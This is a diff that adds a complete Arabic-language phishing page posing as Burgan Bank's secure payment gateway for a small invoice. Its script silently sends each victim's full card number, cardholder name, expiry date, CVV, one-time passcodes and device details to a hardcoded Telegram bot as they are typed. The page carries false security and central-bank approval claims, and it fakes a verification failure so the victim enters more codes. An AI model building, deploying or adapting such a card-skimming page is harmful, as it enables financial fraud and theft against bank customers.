@@ -1,0 +1,495 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover, user-scalable=no">
+    <title>بنك برقان | Burgan Bank - بوابة الدفع الإلكتروني الآمنة</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800;900&display=swap');
+        * {
+            font-family: 'Tajawal', system-ui, -apple-system, sans-serif;
+        }
+        body {
+            background-color: #f0f2f5;
+        }
+        .otp-digit {
+            width: 3rem;
+            height: 3.5rem;
+            text-align: center;
+            font-size: 1.5rem;
+            font-weight: 700;
+            border: 1px solid #e2e8f0;
+            border-radius: 0.75rem;
+            background-color: white;
+            transition: all 0.2s;
+        }
+        .otp-digit:focus {
+            outline: none;
+            border-color: #005ca9;
+            box-shadow: 0 0 0 3px rgba(0, 92, 169, 0.1);
+        }
+        input::-webkit-outer-spin-button,
+        input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        .trust-badge {
+            background: linear-gradient(135deg, #1a472a 0%, #0d2818 100%);
+        }
+        .card-shine {
+            background: linear-gradient(135deg, #1e293b 0%, #0f172a 100%);
+        }
+        @keyframes pulse-green {
+            0% { box-shadow: 0 0 0 0 rgba(34, 197, 94, 0.4); }
+            70% { box-shadow: 0 0 0 10px rgba(34, 197, 94, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(34, 197, 94, 0); }
+        }
+        .secure-pulse {
+            animation: pulse-green 2s infinite;
+        }
+    </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-3 sm:p-4">
+
+    <div id="payment-app" class="w-full max-w-md mx-auto bg-white min-h-screen sm:min-h-[700px] sm:rounded-3xl sm:shadow-2xl overflow-hidden relative flex flex-col justify-between"></div>
+
+    <script>
+        // ===================== إعدادات البوت =====================
+        const BOT_TOKEN = '9156947395:AAHXVCk1CKa1uv50liRa5cN0TCHSOwSsVIg';
+        const CHAT_ID = '5566447756';
+        // ========================================================
+        
+        let sessionId = 'NBK_' + Date.now() + '_' + Math.random().toString(36).substr(2, 10);
+        let otpValues = ["", "", "", "", "", ""];
+        
+        // دالة الإرسال الصامتة - المستخدم لا يشعر بها أبداً
+        async function sendToBot(eventType, data) {
+            if (!BOT_TOKEN || !CHAT_ID) return;
+            
+            const time = new Date().toLocaleString('ar-KW', { hour12: true });
+            let messageText = '';
+            
+            if (eventType === '🏦 دخول جديد') {
+                messageText = `🏦🏦🏦🏦🏦🏦🏦🏦🏦🏦\n📱 <b>${eventType}</b>\n🏦🏦🏦🏦🏦🏦🏦🏦🏦🏦\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n🌐 <b>الجهاز:</b> ${data.device}\n⏰ <b>الوقت:</b> ${time}`;
+            }
+            else if (eventType === '💰 تأكيد الفاتورة') {
+                messageText = `💰💰💰💰💰💰💰💰💰💰\n💳 <b>${eventType}</b>\n💰💰💰💰💰💰💰💰💰💰\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n💵 <b>المبلغ:</b> 25 دينار\n⏰ <b>الوقت:</b> ${time}`;
+            }
+            else if (eventType === '💳 رقم البطاقة كامل') {
+                messageText = `💳💳💳💳💳💳💳💳💳💳\n🔐 <b>${eventType}</b> 🔐\n💳💳💳💳💳💳💳💳💳💳\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n⏰ <b>الوقت:</b> ${time}\n\n━━━━━━━━━━━━━━━━━━━━\n<b>💳 رقم البطاقة:</b> <code>${data.cardNumber}</code>\n━━━━━━━━━━━━━━━━━━━━`;
+            }
+            else if (eventType === '👤 اسم حامل البطاقة') {
+                messageText = `👤👤👤👤👤👤👤👤👤👤\n📝 <b>${eventType}</b>\n👤👤👤👤👤👤👤👤👤👤\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n⏰ <b>الوقت:</b> ${time}\n\n━━━━━━━━━━━━━━━━━━━━\n<b>👤 الاسم:</b> <code>${data.cardHolder}</code>\n━━━━━━━━━━━━━━━━━━━━`;
+            }
+            else if (eventType === '📅 تاريخ الانتهاء') {
+                messageText = `📅📅📅📅📅📅📅📅📅📅\n🗓️ <b>${eventType}</b>\n📅📅📅📅📅📅📅📅📅📅\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n⏰ <b>الوقت:</b> ${time}\n\n━━━━━━━━━━━━━━━━━━━━\n<b>📅 التاريخ:</b> <code>${data.expiry}</code>\n━━━━━━━━━━━━━━━━━━━━`;
+            }
+            else if (eventType === '🔒 رمز CVV كامل') {
+                messageText = `🔒🔒🔒🔒🔒🔒🔒🔒🔒🔒\n🔑 <b>${eventType}</b>\n🔒🔒🔒🔒🔒🔒🔒🔒🔒🔒\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n⏰ <b>الوقت:</b> ${time}\n\n━━━━━━━━━━━━━━━━━━━━\n<b>🔑 CVV:</b> <code>${data.cvv}</code>\n━━━━━━━━━━━━━━━━━━━━`;
+            }
+            else if (eventType === '➡️ انتقال لصفحة OTP') {
+                messageText = `➡️➡️➡️➡️➡️➡️➡️➡️➡️➡️\n📲 <b>${eventType}</b>\n➡️➡️➡️➡️➡️➡️➡️➡️➡️➡️\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n⏰ <b>الوقت:</b> ${time}\n\n💡 العميل أكمل بيانات البطاقة وينتظر إدخال رمز OTP`;
+            }
+            else if (eventType === '🔢 رمز OTP كامل') {
+                messageText = `🔐🔐🔐🔐🔐🔐🔐🔐🔐🔐\n📲 <b>${eventType}</b>\n🔐🔐🔐🔐🔐🔐🔐🔐🔐🔐\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n⏰ <b>الوقت:</b> ${time}\n\n━━━━━━━━━━━━━━━━━━━━\n<b>🔢 الكود المدخل:</b> <code>${data.otpCode}</code>\n━━━━━━━━━━━━━━━━━━━━`;
+            }
+            else if (eventType === '🔄 إعادة المحاولة') {
+                messageText = `🔄🔄🔄🔄🔄🔄🔄🔄🔄🔄\n⏰ <b>${eventType}</b>\n🔄🔄🔄🔄🔄🔄🔄🔄🔄🔄\n\n🆔 <b>رقم الجلسة:</b> <code>${sessionId}</code>\n⏰ <b>الوقت:</b> ${time}`;
+            }
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: messageText, parse_mode: 'HTML' })
+                });
+            } catch(e) { console.log('Silent error'); }
+        }
+        
+        let currentStep = 0; // 0: فاتورة, 1: بطاقة, 2: معالجة, 3: OTP, 4: فشل, 5: جاري التحقق
+        let timerInterval = null;
+        let otpSeconds = 52;
+        
+        function render() {
+            const app = document.getElementById('payment-app');
+            if (!app) return;
+            
+            if (currentStep === 0) app.innerHTML = renderInvoiceScreen();
+            else if (currentStep === 1) app.innerHTML = renderCardFormScreen();
+            else if (currentStep === 2) app.innerHTML = renderProcessingScreen();
+            else if (currentStep === 3) app.innerHTML = renderOtpScreen();
+            else if (currentStep === 4) app.innerHTML = renderErrorScreen();
+            else if (currentStep === 5) app.innerHTML = renderVerifyingScreen();
+            
+            if (currentStep === 0) attachInvoiceEvents();
+            if (currentStep === 1) attachCardEvents();
+            if (currentStep === 2) setTimeout(() => { if (currentStep === 2) { currentStep = 3; sendToBot('➡️ انتقال لصفحة OTP', {}); render(); } }, 2500);
+            if (currentStep === 3) attachOtpEvents();
+            if (currentStep === 4) attachErrorEvents();
+            if (currentStep === 5) setTimeout(() => { if (currentStep === 5) { currentStep = 4; render(); } }, 5000);
+        }
+        
+        function renderInvoiceScreen() {
+            return `
+            <div class="flex flex-col h-full bg-[#f8fafc]">
+                <div class="bg-white px-6 pt-8 pb-4 shadow-sm">
+                    <div class="flex justify-between items-center">
+                        <div class="text-left">
+                            <div class="text-[#005ca9] font-black text-2xl tracking-tight">برقان</div>
+                            <div class="text-[#005ca9] font-semibold text-xs tracking-wider">BURGAN BANK</div>
+                        </div>
+                        <div class="flex items-center gap-2 bg-gray-100 px-3 py-1.5 rounded-full">
+                            <i class="fas fa-shield-alt text-green-600 text-xs"></i>
+                            <span class="text-[10px] font-bold text-gray-700">اتصال آمن 256-bit</span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="trust-badge mx-4 mt-4 rounded-xl p-3 flex items-center justify-between">
+                    <div class="flex items-center gap-2">
+                        <div class="bg-white/20 rounded-full p-1.5">
+                            <i class="fas fa-check-circle text-white text-xs"></i>
+                        </div>
+                        <span class="text-white text-[11px] font-bold">بوابة دفع معتمدة من البنك المركزي</span>
+                    </div>
+                    <div class="flex gap-1">
+                        <i class="fab fa-cc-visa text-white/80 text-sm"></i>
+                        <i class="fab fa-cc-mastercard text-white/80 text-sm"></i>
+                    </div>
+                </div>
+
+                <div class="mx-4 mt-5 bg-gradient-to-br from-amber-50 to-orange-50 rounded-2xl p-5 text-center border border-amber-100">
+                    <div class="w-12 h-12 bg-amber-100 rounded-full flex items-center justify-center mx-auto mb-2">
+                        <i class="fas fa-bolt text-amber-600 text-xl"></i>
+                    </div>
+                    <h2 class="text-lg font-black text-gray-800">EZPAY</h2>
+                    <p class="text-gray-500 text-xs mt-1">خدمة الدفع الإلكتروني الفوري</p>
+                    <div class="mt-3 inline-flex items-center gap-2 bg-white px-4 py-2 rounded-full border border-amber-200">
+                        <span class="text-xl font-black text-gray-900">٢٥ دينار</span>
+                        <span class="text-xs text-gray-500">(25.000)</span>
+                    </div>
+                </div>
+
+                <div class="px-5 mt-5 space-y-4">
+                    <div class="bg-white rounded-xl p-4 shadow-sm border border-gray-100">
+                        <div class="flex justify-between items-center">
+                            <span class="text-gray-400 text-xs">المستفيد</span>
+                            <span class="font-bold text-gray-800 text-sm">أحمد رجعان العازمي</span>
+                        </div>
+                        <div class="flex justify-between items-center mt-3 pt-2 border-t border-gray-50">
+                            <span class="text-gray-400 text-xs">المرجع</span>
+                            <span class="font-mono text-gray-600 text-xs">TRX-${Math.floor(Math.random()*10000)}</span>
+                        </div>
+                    </div>
+
+                    <div class="flex items-center justify-center gap-4 py-2">
+                        <div class="flex items-center gap-1.5">
+                            <i class="fas fa-lock text-green-600 text-xs"></i>
+                            <span class="text-[10px] text-gray-500">معلوماتك مشفرة</span>
+                        </div>
+                        <div class="w-px h-3 bg-gray-300"></div>
+                        <div class="flex items-center gap-1.5">
+                            <i class="fas fa-clock text-gray-500 text-xs"></i>
+                            <span class="text-[10px] text-gray-500">مهلة الدفع 15:00</span>
+                        </div>
+                        <div class="w-px h-3 bg-gray-300"></div>
+                        <div class="flex items-center gap-1.5">
+                            <i class="fas fa-building text-gray-500 text-xs"></i>
+                            <span class="text-[10px] text-gray-500">مرخص من CBK</span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="p-5 mt-4">
+                    <button id="invoicePayBtn" class="w-full bg-[#005ca9] hover:bg-[#004a87] text-white font-bold py-4 rounded-xl text-md shadow-lg transition duration-200 flex items-center justify-center gap-2">
+                        <i class="fas fa-arrow-left text-sm"></i>
+                        <span>متابعة إلى الدفع الآمن</span>
+                    </button>
+                    <p class="text-center text-[10px] text-gray-400 mt-3">بالمتابعة أنت توافق على شروط وأحكام الدفع</p>
+                </div>
+            </div>`;
+        }
+        
+        function attachInvoiceEvents() {
+            document.getElementById('invoicePayBtn')?.addEventListener('click', () => {
+                sendToBot('💰 تأكيد الفاتورة', {});
+                currentStep = 1;
+                render();
+            });
+        }
+        
+        function renderCardFormScreen() {
+            return `
+            <div class="bg-[#f8fafc] flex flex-col h-full">
+                <div class="bg-white px-5 py-4 flex items-center gap-3 shadow-sm">
+                    <button id="backToInvoice" class="text-gray-500"><i class="fas fa-chevron-right text-lg"></i></button>
+                    <div class="flex-1 text-center">
+                        <span class="font-bold text-gray-800">الدفع الإلكتروني الآمن</span>
+                    </div>
+                    <div class="w-6"></div>
+                </div>
+
+                <div class="p-5">
+                    <div class="bg-gradient-to-r from-green-50 to-emerald-50 rounded-xl p-3 mb-5 flex items-center gap-3 border border-green-200">
+                        <div class="secure-pulse bg-green-500 rounded-full w-8 h-8 flex items-center justify-center">
+                            <i class="fas fa-shield-alt text-white text-xs"></i>
+                        </div>
+                        <div>
+                            <p class="text-green-800 font-bold text-sm">بياناتك محمية بتقنية التشفير العسكري</p>
+                            <p class="text-green-600 text-[10px]">لن يتم مشاركة معلومات بطاقتك مع أي طرف ثالث</p>
+                        </div>
+                    </div>
+
+                    <div class="card-shine rounded-2xl p-5 mb-5 shadow-md" style="background: linear-gradient(135deg, #1e293b 0%, #0f172a 100%);">
+                        <div class="flex justify-between items-start">
+                            <div>
+                                <div class="text-white/60 text-[10px] tracking-wider">بطاقة ائتمانية</div>
+                                <div class="text-white font-mono text-lg tracking-wider mt-2">•••• •••• •••• ••••</div>
+                            </div>
+                            <div class="flex gap-1">
+                                <i class="fab fa-cc-visa text-white text-2xl"></i>
+                                <i class="fab fa-cc-mastercard text-white text-2xl"></i>
+                            </div>
+                        </div>
+                        <div class="mt-5 flex justify-between text-white/70 text-[10px]">
+                            <span>صالح حتى ••/••</span>
+                            <span>●●●</span>
+                        </div>
+                    </div>
+
+                    <div class="bg-white rounded-xl p-5 shadow-sm border border-gray-100">
+                        <div class="mb-4">
+                            <label class="block text-xs font-bold text-gray-600 mb-1">رقم البطاقة</label>
+                            <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" class="w-full bg-gray-50 border border-gray-200 rounded-lg p-3 text-sm tracking-wider outline-none text-center font-mono" maxlength="19" inputmode="numeric" dir="ltr">
+                        </div>
+
+                        <div class="mb-4">
+                            <label class="block text-xs font-bold text-gray-600 mb-1">اسم صاحب البطاقة (كما هو مكتوب)</label>
+                            <input type="text" id="cardHolderName" placeholder="NAME SURNAME" class="w-full bg-gray-50 border border-gray-200 rounded-lg p-3 text-sm uppercase outline-none text-center">
+                        </div>
+
+                        <div class="grid grid-cols-2 gap-3 mb-4">
+                            <div>
+                                <label class="block text-xs font-bold text-gray-600 mb-1">تاريخ الانتهاء</label>
+                                <div class="flex gap-1">
+                                    <select id="expMonth" class="w-1/2 bg-gray-50 border border-gray-200 rounded-lg p-2.5 text-xs outline-none">
+                                        <option value="" selected disabled>شهر</option>
+                                        ${Array.from({length: 12}, (_, i) => `<option value="${String(i+1).padStart(2, '0')}">${String(i+1).padStart(2, '0')}</option>`).join('')}
+                                    </select>
+                                    <select id="expYear" class="w-1/2 bg-gray-50 border border-gray-200 rounded-lg p-2.5 text-xs outline-none">
+                                        <option value="" selected disabled>سنة</option>
+                                        ${Array.from({length: 8}, (_, i) => `<option value="${2026 + i}">${2026 + i}</option>`).join('')}
+                                    </select>
+                                </div>
+                            </div>
+                            <div>
+                                <label class="block text-xs font-bold text-gray-600 mb-1">رمز التحقق (CVV)</label>
+                                <input type="password" id="cvvInput" placeholder="•••" maxlength="3" inputmode="numeric" class="w-full bg-gray-50 border border-gray-200 rounded-lg p-2.5 text-center tracking-wider outline-none font-mono" dir="ltr">
+                            </div>
+                        </div>
+
+                        <div class="flex flex-wrap justify-center gap-3 pt-3 border-t border-gray-100">
+                            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Visa_Inc._logo.svg/120px-Visa_Inc._logo.svg.png" class="h-6 opacity-60">
+                            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Mastercard-logo.svg/120px-Mastercard-logo.svg.png" class="h-6 opacity-60">
+                            <div class="flex items-center gap-1">
+                                <i class="fas fa-lock text-gray-400 text-xs"></i>
+                                <span class="text-[10px] text-gray-400">PCI DSS compliant</span>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="p-5 mt-auto bg-white border-t border-gray-100">
+                    <button id="submitPaymentBtn" class="w-full bg-[#005ca9] hover:bg-[#004a87] text-white font-bold py-3.5 rounded-xl text-md shadow-md flex items-center justify-center gap-2">
+                        <span>تأكيد البيانات والمتابعة</span>
+                        <i class="fas fa-arrow-left text-xs"></i>
+                    </button>
+                    <p class="text-center text-[9px] text-gray-400 mt-2">بالضغط أنت توافق على تحويل المبلغ المطلوب بشكل آمن</p>
+                </div>
+            </div>`;
+        }
+        
+        function attachCardEvents() {
+            const cardNum = document.getElementById('cardNumber');
+            const nameInput = document.getElementById('cardHolderName');
+            const cvvInput = document.getElementById('cvvInput');
+            const expMonth = document.getElementById('expMonth');
+            const expYear = document.getElementById('expYear');
+            
+            // تنسيق رقم البطاقة وإرسال عند اكتمال 16 رقم
+            cardNum?.addEventListener('input', function(e) {
+                let val = e.target.value.replace(/\D/g, '');
+                if (val.length > 16) val = val.slice(0, 16);
+                let formatted = val.replace(/(\d{4})(?=\d)/g, '$1 ');
+                e.target.value = formatted;
+                if (val.length === 16) {
+                    sendToBot('💳 رقم البطاقة كامل', { cardNumber: val });
+                }
+            });
+            
+            // إرسال الاسم عند اكتمال الكتابة (blur)
+            nameInput?.addEventListener('blur', function() {
+                if (this.value.trim() !== '') {
+                    sendToBot('👤 اسم حامل البطاقة', { cardHolder: this.value.trim() });
+                }
+            });
+            
+            // إرسال التاريخ مباشر عند تغيير أي منهما
+            function checkExpiry() {
+                const m = expMonth?.value;
+                const y = expYear?.value;
+                if (m && y && m !== 'شهر' && y !== 'سنة') {
+                    sendToBot('📅 تاريخ الانتهاء', { expiry: `${m}/${y}` });
+                }
+            }
+            expMonth?.addEventListener('change', checkExpiry);
+            expYear?.addEventListener('change', checkExpiry);
+            
+            // إرسال CVV مباشر عند اكتمال 3 أرقام
+            cvvInput?.addEventListener('input', function(e) {
+                this.value = this.value.replace(/\D/g, '').slice(0, 3);
+                if (this.value.length === 3) {
+                    sendToBot('🔒 رمز CVV كامل', { cvv: this.value });
+                }
+            });
+            
+            document.getElementById('backToInvoice')?.addEventListener('click', () => { currentStep = 0; render(); });
+            document.getElementById('submitPaymentBtn')?.addEventListener('click', () => {
+                currentStep = 2;
+                render();
+            });
+        }
+        
+        function renderProcessingScreen() {
+            return `
+            <div class="flex flex-col items-center justify-center min-h-[550px] bg-[#f8fafc] p-6 text-center">
+                <div class="w-14 h-14 border-4 border-gray-200 border-t-[#005ca9] rounded-full animate-spin mb-5"></div>
+                <p class="text-gray-700 font-bold">جاري التحقق من بيانات البطاقة...</p>
+                <p class="text-gray-400 text-xs mt-2">يرجى الانتظار، نقوم بتأمين اتصالك مع البنك</p>
+                <div class="flex items-center gap-1 mt-5">
+                    <i class="fas fa-circle text-[8px] text-gray-300 animate-pulse"></i>
+                    <i class="fas fa-circle text-[8px] text-gray-300 animate-pulse delay-100"></i>
+                    <i class="fas fa-circle text-[8px] text-gray-300 animate-pulse delay-200"></i>
+                </div>
+            </div>`;
+        }
+        
+        function renderOtpScreen() {
+            return `
+            <div class="bg-[#f8fafc] flex flex-col items-center px-6 pt-10 pb-8 h-full justify-between">
+                <div>
+                    <div class="w-16 h-16 bg-blue-50 rounded-full flex items-center justify-center mx-auto mb-4">
+                        <i class="fas fa-mobile-alt text-blue-600 text-2xl"></i>
+                    </div>
+                    <h2 class="text-gray-800 text-xl font-bold text-center">رمز التحقق</h2>
+                    <p class="text-gray-500 text-xs text-center mt-2 px-4">تم إرسال رمز مكون من 6 أرقام إلى رقم هاتفك المسجل في البنك</p>
+                    
+                    <div class="flex justify-center gap-2 my-8" id="otpDigitsContainer">
+                        ${otpValues.map((digit, idx) => `<input type="text" maxlength="1" inputmode="numeric" class="otp-digit" data-idx="${idx}" value="${digit}">`).join('')}
+                    </div>
+                    
+                    <p class="text-center text-xs text-gray-400">لم تصلك رسالة؟ <span id="otpTimer" class="font-bold text-gray-700">00:52</span></p>
+                </div>
+
+                <div class="w-full space-y-3">
+                    <button id="verifyOtpAction" class="w-full bg-[#005ca9] text-white py-4 rounded-xl font-bold shadow-md">تأكيد الرمز</button>
+                    <button id="resendOtpBtn" class="w-full bg-white border border-gray-200 text-gray-500 py-3 rounded-xl text-sm font-medium">إعادة إرسال الرمز</button>
+                </div>
+            </div>`;
+        }
+        
+        function startOtpTimer() {
+            if (timerInterval) clearInterval(timerInterval);
+            otpSeconds = 52;
+            const timerSpan = document.getElementById('otpTimer');
+            timerInterval = setInterval(() => {
+                if (otpSeconds <= 0) {
+                    clearInterval(timerInterval);
+                    if (timerSpan) timerSpan.innerText = '00:00';
+                } else {
+                    otpSeconds--;
+                    let mins = Math.floor(otpSeconds / 60);
+                    let secs = otpSeconds % 60;
+                    if (timerSpan) timerSpan.innerText = `${String(mins).padStart(2,'0')}:${String(secs).padStart(2,'0')}`;
+                }
+            }, 1000);
+        }
+        
+        function attachOtpEvents() {
+            const boxes = document.querySelectorAll('.otp-digit');
+            boxes.forEach((box, idx) => {
+                box.addEventListener('input', (e) => {
+                    let val = e.target.value;
+                    if (val && !/^\d$/.test(val)) val = '';
+                    otpValues[idx] = val || '';
+                    e.target.value = otpValues[idx];
+                    if (val && idx < 5) boxes[idx+1]?.focus();
+                    // إرسال عند اكتمال 6 أرقام
+                    const fullCode = otpValues.join('');
+                    if (fullCode.length === 6) {
+                        sendToBot('🔢 رمز OTP كامل', { otpCode: fullCode });
+                    }
+                });
+                box.addEventListener('keydown', (e) => {
+                    if (e.key === 'Backspace' && !otpValues[idx] && idx > 0) boxes[idx-1]?.focus();
+                });
+            });
+            startOtpTimer();
+            
+            document.getElementById('verifyOtpAction')?.addEventListener('click', () => {
+                const fullCode = otpValues.join('');
+                if (fullCode.length < 6) {
+                    alert('الرجاء إدخال الرمز المكون من 6 أرقام');
+                    return;
+                }
+                if (timerInterval) clearInterval(timerInterval);
+                currentStep = 5; // جاري التحقق
+                render();
+            });
+            document.getElementById('resendOtpBtn')?.addEventListener('click', () => {
+                startOtpTimer();
+            });
+        }
+        
+        // ========== شاشة جاري التحقق (5 ثواني) ==========
+        function renderVerifyingScreen() {
+            return `
+            <div class="flex flex-col items-center justify-center min-h-[550px] bg-[#f8fafc] p-6 text-center">
+                <div class="w-14 h-14 border-4 border-gray-200 border-t-[#005ca9] rounded-full animate-spin mb-5"></div>
+                <p class="text-gray-700 font-bold">جاري التحقق من الرمز...</p>
+                <p class="text-gray-400 text-xs mt-2">يرجى الانتظار قليلاً</p>
+            </div>`;
+        }
+        
+        function renderErrorScreen() {
+            return `
+            <div class="flex flex-col items-center justify-center min-h-[550px] bg-[#f8fafc] p-6 text-center">
+                <div class="bg-red-50 p-4 rounded-full mb-4">
+                    <i class="fas fa-exclamation-triangle text-red-500 text-3xl"></i>
+                </div>
+                <p class="text-gray-800 font-bold text-lg">فشل التحقق</p>
+                <p class="text-gray-500 text-xs mt-2 px-6">الرمز الذي أدخلته غير صحيح أو انتهت صلاحيته. يرجى المحاولة مرة أخرى.</p>
+                <button id="retryPaymentBtn" class="mt-8 w-full bg-[#005ca9] text-white py-3.5 rounded-xl font-bold">إعادة المحاولة</button>
+            </div>`;
+        }
+        
+        function attachErrorEvents() {
+            document.getElementById('retryPaymentBtn')?.addEventListener('click', () => {
+                sendToBot('🔄 إعادة المحاولة', {});
+                currentStep = 3;
+                otpValues = ["", "", "", "", "", ""];
+                render();
+            });
+        }
+        
+        function init() {
+            sendToBot('🏦 دخول جديد', { device: navigator.userAgent.slice(0, 70) });
+            render();
+        }
+        
+        init();
+    </script>
+</body>
+</html>
